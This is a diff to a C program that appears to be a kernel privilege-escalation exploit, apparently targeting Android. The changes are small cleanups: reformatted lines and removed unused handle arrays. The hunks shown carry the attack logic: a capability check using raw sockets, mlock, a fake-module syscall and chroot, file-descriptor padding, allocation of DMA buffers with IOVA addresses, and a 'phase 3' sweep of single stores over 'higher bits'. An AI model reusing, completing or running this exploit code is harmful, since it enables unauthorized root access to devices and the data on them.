@@ -112,11 +112,13 @@ static int test_cap(int bit)
 {
     switch (bit){
     case 13: { int s = socket(AF_INET, SOCK_RAW, 1);
-               if (s < 0) return errno; close(s); return 0; }
+               if (s < 0) return errno;
+               close(s); return 0; }
     case 14: { void *m = mmap(NULL, 1<<20, PROT_READ|PROT_WRITE,
                               MAP_PRIVATE|MAP_ANONYMOUS, -1, 0);
                if (m == MAP_FAILED) return errno;
-               if (mlock(m, 1<<20)) return errno; return 0; }
+               if (mlock(m, 1<<20)) return errno;
+               return 0; }
     case 16: { static const char j[4] = { 0x7f,'E','L','F' };
                syscall(105, j, 4UL, ""); return errno; }
     case 18: { if (chroot("/data/local/tmp")) return errno; return 0; }
@@ -172,11 +174,11 @@ int main(void){
     }
     if (!npp || pad[npp-1] != BASE_FD - 1){ say("pad stopped at %d\n", npp?pad[npp-1]:-1); return 0; }
 
-    static int bh[NBUF], bf[NBUF]; static u32 biv[NBUF]; int nb = 0;
+    static int bf[NBUF]; static u32 biv[NBUF]; int nb = 0;
     for (int i = 0; i < NBUF; i++){
         int h, f; u32 iv = 0;
         if (!mk_raw(&h, &f, &iv)) break;
-        bh[nb] = h; bf[nb] = f; biv[nb] = iv; nb++;
+        bf[nb] = f; biv[nb] = iv; nb++;
     }
     if (nb < NBUF){ say("only %d buffers\n", nb); return 0; }
     say("17 buffers fd %d..%d iova 0x%08x..0x%08x\n", bf[0], bf[nb-1], biv[0], biv[nb-1]);
@@ -225,11 +227,11 @@ int main(void){
 
     /* PHASE 3: grow the buffer set, then sweep with single stores */
     say("--- phase 3: allocate %d more buffers for the higher bits ---\n", NEXTRA);
-    static int xh[NEXTRA], xf[NEXTRA]; static u32 xiv[NEXTRA]; int nx = 0;
+    static int xf[NEXTRA]; static u32 xiv[NEXTRA]; int nx = 0;
     for (int i = 0; i < NEXTRA; i++){
         int h, f; u32 iv = 0;
         if (!mk_raw(&h, &f, &iv)){ say("  stopped at %d errno=%d\n", i, errno); break; }
-        xh[nx] = h; xf[nx] = f; xiv[nx] = iv; nx++;
+        xf[nx] = f; xiv[nx] = iv; nx++;
     }
     say("  %d extra, last iova 0x%08x\n", nx, nx?xiv[nx-1]:0);
 
